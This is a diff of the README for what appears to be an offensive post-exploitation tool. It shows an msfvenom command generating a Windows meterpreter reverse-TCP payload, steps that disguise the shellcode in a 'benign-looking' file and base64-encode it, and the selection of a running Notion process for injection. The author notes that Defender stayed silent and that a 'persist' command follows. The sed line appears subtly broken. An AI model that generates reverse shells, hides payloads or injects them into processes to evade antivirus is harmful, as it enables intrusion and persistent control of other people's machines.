@@ -95,8 +95,8 @@ msfvenom -p x64/windows/meterpreter_reverse_tcp -f csharp -o payload.cs LHOST=<y
 Then remove any characters that are not `0xNN` or `,`. Save this as a new file, like `note.txt` or something else benign-looking.
 
 ```bash
-# Remove unwanted characters
-sed -i "s/[^0x0-9]//g" payload.cs > note.txt
+# Remove unwanted characters from the msfvenom output
+sed -i "s/[^0x0-9a-z]//g" payload.cs | tail -n+2 > note.txt
 ```
 Then encode the data `[b64_iterations]` number of times.
 
@@ -128,7 +128,17 @@ To inject, we need something to inject into. Let's get a process using `ps`.
 
 Looks like Notion is actually running. Great, let's use that.
 
+![image](https://user-images.githubusercontent.com/6811816/155031783-29c80b5e-143d-4162-8599-800c8952d4bf.png)
 
+Don't forget to remove that hyperlink! 
+
+![image](https://user-images.githubusercontent.com/6811816/155031815-e209c5e3-0bb6-4f54-b11e-38f4f737ce70.png)
+
+Aaand jackpot.
+
+![image](https://user-images.githubusercontent.com/6811816/155031864-5ad8a80c-2889-49b1-b610-5ea9c791d24f.png)
+
+Defender was on the entire time for this example, and didn't make a peep.
 
 ## `persist`
 **Usage:** `persist [method] [[params]]`
